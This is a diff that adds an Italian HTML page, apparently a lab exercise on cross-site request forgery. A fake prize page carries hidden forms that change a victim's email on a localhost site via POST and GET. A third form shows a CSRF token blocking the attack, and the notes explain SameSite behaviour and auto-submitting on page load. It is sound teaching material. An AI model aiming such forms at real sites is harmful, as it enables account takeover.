@@ -1,0 +1,41 @@
+<!doctype html>
+<html lang="it"><head><meta charset="utf-8"><title>Hai vinto!</title>
+<style>body{font-family:system-ui,sans-serif;max-width:46rem;margin:2rem auto;padding:0 1rem;background:#fff4f4}
+button{font-size:1.1rem;padding:.6rem 1rem;margin:.3rem 0}.n{color:#666;font-size:.9rem}</style></head>
+<body>
+<h1>Complimenti, hai vinto un buono da 500 &euro;!</h1>
+<p>Sito dell'attaccante (<code>127.0.0.1:9000</code>). Ogni pulsante invia di nascosto una richiesta a
+<code>localhost:8000</code>: il browser ci allega da solo il cookie di sessione della vittima.</p>
+
+<!-- >>> attacco-post -->
+<!-- Attacco 1: form nascosto che punta al sito della vittima, inviato via JavaScript -->
+<form id="f1" method="post" action="http://localhost:8000/cambia_email.php">
+  <input type="hidden" name="email" value="attaccante@evil.example">
+</form>
+<button onclick="document.getElementById('f1').submit()">Ritira il premio (POST)</button>
+<!-- <<< attacco-post -->
+<p class="n">In Firefox e Safari funziona sempre. In Chrome e Edge funziona solo nei primi 2 minuti dopo il login:
+un cookie senza attributo SameSite viene trattato come <code>Lax</code>.</p>
+
+<!-- >>> attacco-get -->
+<!-- Attacco 2: la stessa cosa con una semplice navigazione GET (il server usa $_REQUEST) -->
+<form id="f2" method="get" action="http://localhost:8000/cambia_email.php">
+  <input type="hidden" name="email" value="attaccante-get@evil.example">
+</form>
+<button onclick="document.getElementById('f2').submit()">Ritira il premio (GET)</button>
+<!-- <<< attacco-get -->
+<p class="n">Funziona anche con <code>SameSite=Lax</code>, che lascia passare le navigazioni GET: per questo
+un'azione che modifica dati non deve mai rispondere a una GET.</p>
+
+<!-- >>> attacco-sicuro -->
+<!-- Attacco 3: lo stesso form contro la versione con token. L'attaccante non conosce il token. -->
+<form id="f3" method="post" action="http://localhost:8000/cambia_email_sicuro.php">
+  <input type="hidden" name="email" value="attaccante@evil.example">
+  <input type="hidden" name="csrf_token" value="indovino?">
+</form>
+<button onclick="document.getElementById('f3').submit()">Ritira il premio (versione con token)</button>
+<!-- <<< attacco-sicuro -->
+<p class="n">Risposta: 403, &laquo;token CSRF mancante o sbagliato&raquo;.</p>
+<p class="n">Un attacco vero partirebbe da solo al caricamento della pagina, ad esempio con
+<code>&lt;body onload="document.forms[0].submit()"&gt;</code>, magari dentro un iframe invisibile.</p>
+</body></html>
